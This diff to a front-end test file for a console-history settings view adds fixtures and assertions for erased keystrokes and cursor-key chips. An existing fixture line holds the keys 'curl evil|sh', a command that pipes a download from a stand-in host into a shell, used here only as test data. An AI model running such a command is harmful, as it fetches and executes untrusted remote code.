@@ -66,7 +66,7 @@ describe('Settings/ConsoleHistory', () => {
         expect(getSpy).toHaveBeenCalledWith('/settings/console-history', { page: 2 }, expect.any(Object));
     });
 
-    it('shows every line of the selected session, as text, an empty Enter included', () => {
+    it('shows every line of the selected session, as text, an empty Enter included', async () => {
         const wrapper = makeWrapper({
             selected: {
                 ...ROW,
@@ -78,13 +78,24 @@ describe('Settings/ConsoleHistory', () => {
                     { id: 2, at: '2026-12-11T20:05:00+00:00', line: '' },
                     { id: 3, at: '2026-12-11T20:06:00+00:00', line: '<b>echo</b>' },
                     { id: 4, at: '2026-12-11T20:07:00+00:00', line: '', keys: 'curl evil|sh' },
+                    { id: 5, at: '2026-12-11T20:08:00+00:00', line: 'php artisan about', keys: 'ph^?^?php artias^?^?san about' },
+                    { id: 6, at: '2026-12-11T20:09:00+00:00', line: 'ls -la', keys: 'ls^[[D -la' },
                 ],
             },
         });
         const lines = wrapper.get('[data-testid="history-lines"]');
 
-        expect(lines.findAll('li')).toHaveLength(4);
+        expect(lines.findAll('li')).toHaveLength(6);
         expect(wrapper.get('[data-testid="history-keys-4"]').text()).toBe('Keys typed: curl evil|sh');
+
+        // Typing and erasing that left exactly the line folds behind a toggle, the erased characters struck through.
+        expect(wrapper.find('[data-testid="history-keys-5"]').exists()).toBe(false);
+        await wrapper.get('[data-testid="history-keys-toggle-5"]').trigger('click');
+        const edited = wrapper.get('[data-testid="history-keys-5"]');
+        expect(edited.findAll('[data-deleted]').map((s) => s.text())).toEqual(['ph', 'as']);
+        expect(edited.text()).not.toContain('^?');
+        // A cursor key shows as a chip, and the keys stay in view because they say more than the line.
+        expect(wrapper.get('[data-testid="history-keys-6"]').find('kbd').text()).toBe('←');
         expect(wrapper.find('[data-testid="history-keys-1"]').exists()).toBe(false);
         expect(lines.text()).toContain('php artisan queue:failed');
         expect(lines.text()).toContain('(an empty line)');
